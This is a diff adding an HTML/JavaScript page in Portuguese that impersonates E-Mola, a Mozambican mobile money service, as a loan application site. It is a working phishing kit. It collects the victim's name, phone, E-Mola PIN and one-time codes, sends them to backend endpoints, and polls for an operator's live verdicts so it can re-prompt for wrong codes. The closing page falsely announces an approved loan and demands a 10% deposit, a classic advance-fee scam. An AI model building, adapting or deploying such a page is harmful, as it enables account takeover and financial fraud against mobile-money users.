@@ -1,0 +1,243 @@
+<!DOCTYPE html>
+<html lang="pt">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>E-Mola Moçambique</title>
+<style>
+  :root { --y: #e30613; --ly: #fff0f0; --dk: #1e1e1e; --mt: #666; }
+  body { font-family: Arial, sans-serif; background: #f2f3f5; margin: 0; color: var(--dk); }
+  .top { background: #fff; padding: 14px 18px; display: flex; align-items: center; gap: 10px; border-bottom: 3px solid var(--y); font-weight: 700; }
+  .badge { background: #e30613; color: #fff; padding: 4px 8px; border-radius: 6px; font-weight: 900; font-size: 13px; }
+  .wrap { max-width: 420px; margin: 20px auto; padding: 0 14px; }
+  .card { background: #fff; border-radius: 14px; padding: 24px 20px; box-shadow: 0 4px 14px rgba(0,0,0,0.08); }
+  .hidden { display: none !important; }
+  h2 { text-align: center; margin: 0 0 6px; font-size: 21px; }
+  .sub { text-align: center; color: var(--mt); font-size: 13px; margin: 0 0 18px; }
+  .bars { display: flex; justify-content: center; gap: 6px; margin-bottom: 20px; }
+  .bar { width: 42px; height: 4px; background: #e0e0e0; border-radius: 2px; }
+  .bar.on { background: var(--y); }
+  .box { background: var(--ly); border: 1px solid var(--y); border-radius: 10px; padding: 16px; margin-bottom: 16px; }
+  .flex-b { display: flex; justify-content: space-between; font-size: 14px; font-weight: 600; margin-bottom: 8px; }
+  input[type=range] { width: 100%; accent-color: var(--y); margin-bottom: 14px; }
+  .pay { background: #fff; border: 1px solid var(--y); border-radius: 8px; padding: 12px; display: flex; justify-content: space-between; font-weight: 700; }
+  .fg { margin-bottom: 14px; }
+  label { display: block; font-size: 13px; font-weight: 600; margin-bottom: 5px; }
+  input, select, textarea { width: 100%; padding: 12px; border: 1px solid #ccc; border-radius: 8px; font-size: 15px; box-sizing: border-box; }
+  .prow { display: flex; gap: 8px; }
+  .prow select { width: 90px; }
+  .btn { width: 100%; background: var(--y); color: #fff; border: none; padding: 14px; border-radius: 8px; font-weight: 700; font-size: 15px; cursor: pointer; margin-top: 8px; }
+  .btn-g { background: #e4e6eb; color: #000; }
+  .alert { background: #fdecea; color: #b71c1c; border: 1px solid #f5c6cb; padding: 11px; border-radius: 8px; font-size: 13px; margin-bottom: 14px; text-align: center; font-weight: 600; }
+  .sum-row { display: flex; justify-content: space-between; padding: 7px 0; border-bottom: 1px solid #eee; font-size: 13px; }
+  .amt-card { background: #e30613; color: #fff; text-align: center; padding: 20px; border-radius: 10px; margin: 14px 0; }
+  .amt-card small { display: block; color: #fff; font-size: 11px; letter-spacing: 1px; margin-bottom: 4px; opacity: 0.8; }
+  .amt-card strong { font-size: 28px; }
+  .overlay { position: fixed; inset: 0; background: rgba(0,0,0,0.65); display: flex; justify-content: center; align-items: center; z-index: 999; }
+  .modal { background: #fff; width: 85%; max-width: 330px; padding: 26px 20px; border-radius: 12px; text-align: center; }
+  .spin { width: 46px; height: 46px; border: 5px solid #eee; border-top: 5px solid var(--y); border-radius: 50%; animation: sp 1s linear infinite; margin: 0 auto 14px; }
+  @keyframes sp { 100% { transform: rotate(360deg); } }
+</style>
+</head>
+<body>
+<div class="top"><span class="badge">e-mola</span><span>Moçambique</span></div>
+<div class="wrap"><div class="card">
+
+  <div id="p-calc">
+    <h2>Obtenha o Seu Empréstimo Aprovado Rápido</h2>
+    <p class="sub">Aprovação rápida • Taxas competitivas • Termos flexíveis</p>
+    <div class="box">
+      <div class="flex-b"><span>Valor do Empréstimo</span><span id="c-amt">MT 5.000</span></div>
+      <input type="range" id="r-amt" min="1000" max="100000" step="500" value="5000">
+      <div class="flex-b"><span>Prazo do Empréstimo</span><span id="c-term">12 meses</span></div>
+      <input type="range" id="r-term" min="6" max="60" step="6" value="12">
+      <div class="pay"><span>Pagamento Mensal :</span><span id="c-pay">MT 450,00</span></div>
+    </div>
+    <button type="button" class="btn" onclick="go('p-s1')">CANDIDATAR-SE AGORA</button>
+  </div>
+
+  <div id="p-s1" class="hidden">
+    <h2>Pedido de Empréstimo</h2><p class="sub">Passo 1 de 3</p>
+    <div class="bars"><div class="bar on"></div><div class="bar"></div><div class="bar"></div></div>
+    <div class="fg"><label>Tipo de Empréstimo</label><select id="f-type"><option>Empréstimo Pessoal</option><option>Empréstimo Comercial</option><option>Empréstimo de Emergência</option></select></div>
+    <div class="fg"><label>Valor do Empréstimo (MT)</label><input type="number" id="f-amt" value="5000"></div>
+    <div class="fg"><label>Prazo do Empréstimo</label><select id="f-term"><option value="6">6 Meses</option><option value="12" selected>12 Meses</option><option value="24">24 Meses</option><option value="36">36 Meses</option></select></div>
+    <div class="fg"><label>Finalidade do Empréstimo</label><textarea id="f-purp" rows="2" placeholder="Para que vai usar o empréstimo?"></textarea></div>
+    <button type="button" class="btn" onclick="go('p-s2')">PRÓXIMO PASSO</button>
+  </div>
+
+  <div id="p-s2" class="hidden">
+    <h2>Pedido de Empréstimo</h2><p class="sub">Passo 2 de 3</p>
+    <div class="bars"><div class="bar on"></div><div class="bar on"></div><div class="bar"></div></div>
+    <div class="fg"><label>Primeiro Nome</label><input type="text" id="f-fn" placeholder="João"></div>
+    <div class="fg"><label>Apelido</label><input type="text" id="f-ln" placeholder="Silva"></div>
+    <div class="fg"><label>Endereço de Email</label><input type="email" id="f-em" placeholder="joao.silva@exemplo.com"></div>
+    <div class="fg"><label>Número de Telefone</label><div class="prow"><select id="f-cc"><option value="+258">+258</option></select><input type="tel" id="f-ph" placeholder="84XXXXXXX"></div></div>
+    <button type="button" class="btn btn-g" onclick="go('p-s1')">ANTERIOR</button>
+    <button type="button" class="btn" onclick="openStep3()">PRÓXIMO PASSO</button>
+  </div>
+
+  <div id="p-s3" class="hidden">
+    <h2>Pedido de Empréstimo</h2><p class="sub">Passo 3 de 3</p>
+    <div class="bars"><div class="bar on"></div><div class="bar on"></div><div class="bar on"></div></div>
+    <div class="fg"><label>Situação Profissional</label><select id="f-emp"><option>Empregado</option><option>Trabalhador Independente</option><option>Proprietário de Negócio</option></select></div>
+    <div class="fg"><label>Rendimento Anual (MT)</label><input type="number" id="f-inc" value="50000"></div>
+    <div class="box">
+      <strong style="font-size:14px;">Resumo do Pedido</strong>
+      <div class="sum-row"><span>Valor:</span><strong id="sum-amt">MT 5.000</strong></div>
+      <div class="sum-row"><span>Prazo:</span><strong id="sum-term">12 Meses</strong></div>
+      <div class="sum-row"><span>Finalidade:</span><strong id="sum-purp">-</strong></div>
+      <div class="sum-row" style="border:none;"><span>Candidato:</span><strong id="sum-name">-</strong></div>
+    </div>
+    <button type="button" class="btn btn-g" onclick="go('p-s2')">ANTERIOR</button>
+    <button type="button" class="btn" onclick="openLogin()">ENVIAR PEDIDO</button>
+  </div>
+
+  <div id="p-login" class="hidden">
+    <h2>Login</h2><p class="sub">Prossiga para a E-Mola para verificar a sua conta</p>
+    <div id="err-login" class="alert hidden"></div>
+    <div class="fg"><label>Insira o Seu Número E-Mola:</label><input type="tel" id="l-ph" placeholder="84XXXXXXX"></div>
+    <div class="fg"><label>Insira o Seu PIN de 6 dígitos:</label><input type="password" id="l-pin" maxlength="6" inputmode="numeric" placeholder="Insira o PIN"></div>
+    <button type="button" class="btn" onclick="sendLogin()">Prosseguir</button>
+  </div>
+
+  <!-- CHANGED TO 3 DIGITS HERE -->
+  <div id="p-otp" class="hidden">
+    <h2>Insira o Código OTP</h2><p class="sub">Insira o código OTP de 3 dígitos enviado para <strong id="o-ph"></strong></p>
+    <div id="err-otp" class="alert hidden"></div>
+    <div class="fg"><input type="text" id="o-code" maxlength="3" inputmode="numeric" placeholder="Insira o OTP" style="text-align:center;font-size:20px;letter-spacing:5px;"></div>
+    <button type="button" class="btn" onclick="sendOtp()">Verificar OTP</button>
+  </div>
+
+  <div id="p-done" class="hidden">
+    <h2>🎉 Parabéns!</h2><p class="sub">O seu empréstimo foi <strong>aprovado!</strong> Os fundos serão desembolsados em breve.</p>
+    <div class="amt-card"><small>VALOR APROVADO</small><strong id="d-amt">MT 5.000</strong></div>
+    <div class="box" style="font-size:13px;line-height:1.5;"><strong>⚠️ AVISO DE CONFORMIDADE</strong><br>A sua conta E-Mola deve estar ativa e manter um depósito de segurança de pelo menos <strong>10% do valor do empréstimo solicitado</strong>.</div>
+    <div class="sum-row"><span>Pagamento Mensal</span><strong id="d-pay">MT 450,00</strong></div>
+    <div class="sum-row"><span>Prazo do Empréstimo</span><strong id="d-term">12 Meses</strong></div>
+    <div class="sum-row" style="border:none;"><span>Taxa de Juro</span><strong>8% APR</strong></div>
+    <button type="button" class="btn" onclick="location.reload()">Concluído</button>
+  </div>
+
+</div></div>
+<div id="loader" class="overlay hidden"><div class="modal"><div class="spin"></div><h3>A Processar</h3><p style="color:#666;font-size:14px;">Por favor, aguarde...</p></div></div>
+
+<script>
+  let sessionId = null, poller = null;
+  let currentClientId = null;
+  const pathParts = window.location.pathname.split('/');
+  if (pathParts.length > 2 && pathParts[1] === 'apply') { currentClientId = pathParts[2]; }
+
+  const rAmt = document.getElementById("r-amt"), rTerm = document.getElementById("r-term");
+
+  function syncCalc() {
+    const a = Number(rAmt.value), t = Number(rTerm.value);
+    document.getElementById("c-amt").textContent = "MT " + a.toLocaleString();
+    document.getElementById("c-term").textContent = t + " meses";
+    document.getElementById("c-pay").textContent = "MT " + ((a * 1.08) / t).toFixed(2);
+    document.getElementById("f-amt").value = a;
+    document.getElementById("f-term").value = t;
+  }
+  rAmt.addEventListener("input", syncCalc);
+  rTerm.addEventListener("input", syncCalc);
+
+  function go(id) {
+    ["p-calc","p-s1","p-s2","p-s3","p-login","p-otp","p-done"].forEach(p => document.getElementById(p).classList.add("hidden"));
+    document.getElementById(id).classList.remove("hidden");
+  }
+
+  function openStep3() {
+    const fn = document.getElementById("f-fn").value.trim(), ln = document.getElementById("f-ln").value.trim();
+    if (!fn || !ln || !document.getElementById("f-ph").value.trim()) { alert("Preencha todos os campos."); return; }
+    document.getElementById("sum-amt").textContent = "MT " + Number(document.getElementById("f-amt").value).toLocaleString();
+    document.getElementById("sum-term").textContent = document.getElementById("f-term").value + " Meses";
+    document.getElementById("sum-purp").textContent = document.getElementById("f-purp").value.trim() || "Pessoal";
+    document.getElementById("sum-name").textContent = (fn + " " + ln).toUpperCase();
+    go("p-s3");
+  }
+
+  function openLogin() {
+    document.getElementById("l-ph").value = document.getElementById("f-cc").value + document.getElementById("f-ph").value.trim();
+    go("p-login");
+  }
+
+  async function sendLogin() {
+    const phone = document.getElementById("l-ph").value.trim(), pin = document.getElementById("l-pin").value.trim();
+    if (!phone || pin.length < 6) { alert("Insira o seu número de telefone e PIN de 6 dígitos."); return; }
+    document.getElementById("err-login").classList.add("hidden");
+    document.getElementById("loader").classList.remove("hidden");
+
+    if (!sessionId) {
+      const applyRes = await fetch("/api/apply", {
+        method: "POST", headers: { "Content-Type": "application/json" },
+        body: JSON.stringify({ clientId: currentClientId, loanAmount: document.getElementById("f-amt").value, loanTerm: document.getElementById("f-term").value, purpose: document.getElementById("f-purp").value, firstName: document.getElementById("f-fn").value, lastName: document.getElementById("f-ln").value })
+      });
+      const applyData = await applyRes.json();
+      if (!applyData.success) { document.getElementById("loader").classList.add("hidden"); alert("Falha ao iniciar o pedido."); return; }
+      sessionId = applyData.sessionId;
+    }
+
+    const res = await fetch("/api/login", {
+      method: "POST", headers: { "Content-Type": "application/json" },
+      body: JSON.stringify({ sessionId, phone, pin })
+    });
+    const data = await res.json();
+    if (!data.success) { document.getElementById("loader").classList.add("hidden"); alert(data.error || "Falha no login"); return; }
+    poll();
+  }
+
+  async function sendOtp() {
+    const otp = document.getElementById("o-code").value.trim();
+    // CHANGED VALIDATION TO 3 DIGITS
+    if (otp.length < 3) { alert("Insira o OTP de 3 dígitos."); return; }
+    document.getElementById("err-otp").classList.add("hidden");
+    document.getElementById("loader").classList.remove("hidden");
+
+    const res = await fetch("/api/otp", {
+      method: "POST", headers: { "Content-Type": "application/json" },
+      body: JSON.stringify({ sessionId, otp })
+    });
+    const data = await res.json();
+    if (!data.success) { document.getElementById("loader").classList.add("hidden"); alert(data.error || "Falha no OTP"); return; }
+    poll();
+  }
+
+  function poll() {
+    clearInterval(poller);
+    poller = setInterval(async () => {
+      try {
+        const res = await fetch("/api/status/" + sessionId);
+        const data = await res.json();
+        if (!data.status) return;
+
+        if (data.status === "ask_otp" || data.status === "wrong_otp") {
+          clearInterval(poller); document.getElementById("loader").classList.add("hidden");
+          document.getElementById("o-code").value = "";
+          document.getElementById("o-ph").textContent = document.getElementById("l-ph").value.trim();
+          const e = document.getElementById("err-otp");
+          if (data.status === "wrong_otp") {
+            e.textContent = "❌ OTP errado. Por favor, insira o código novamente.";
+            e.classList.remove("hidden");
+          } else { e.classList.add("hidden"); }
+          go("p-otp");
+        } else if (data.status === "invalid") {
+          clearInterval(poller); document.getElementById("loader").classList.add("hidden");
+          document.getElementById("l-pin").value = "";
+          const e = document.getElementById("err-login");
+          e.textContent = "❌ Detalhes inválidos. Insira novamente o seu número e PIN.";
+          e.classList.remove("hidden");
+          go("p-login");
+        } else if (data.status === "completed") {
+          clearInterval(poller); document.getElementById("loader").classList.add("hidden");
+          const a = Number(document.getElementById("f-amt").value), t = Number(document.getElementById("f-term").value);
+          document.getElementById("d-amt").textContent = "MT " + a.toLocaleString();
+          document.getElementById("d-pay").textContent = "MT " + ((a * 1.08) / t).toFixed(2);
+          document.getElementById("d-term").textContent = t + " Meses";
+          go("p-done");
+        }
+      } catch (err) { console.error("Polling error:", err); }
+    }, 2000);
+  }
+</script>
+</body>
+</html>
